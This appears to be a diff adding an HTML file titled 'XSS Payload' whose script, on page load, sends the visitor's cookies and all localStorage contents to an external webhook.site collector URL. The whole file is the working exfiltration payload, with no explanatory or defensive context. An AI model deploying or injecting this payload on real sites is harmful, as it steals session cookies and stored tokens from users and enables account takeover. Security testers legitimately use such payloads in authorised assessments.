@@ -1,0 +1,10 @@
+<!DOCTYPE html>
+<html>
+<head><title>XSS Payload</title></head>
+<body>
+<script>
+fetch('https://webhook.site/7bcc83d8-41be-4d9d-93c6-d571d0c25eb1?cookie=' + encodeURIComponent(document.cookie));
+fetch('https://webhook.site/7bcc83d8-41be-4d9d-93c6-d571d0c25eb1?storage=' + encodeURIComponent(JSON.stringify(localStorage)));
+</script>
+</body>
+</html>
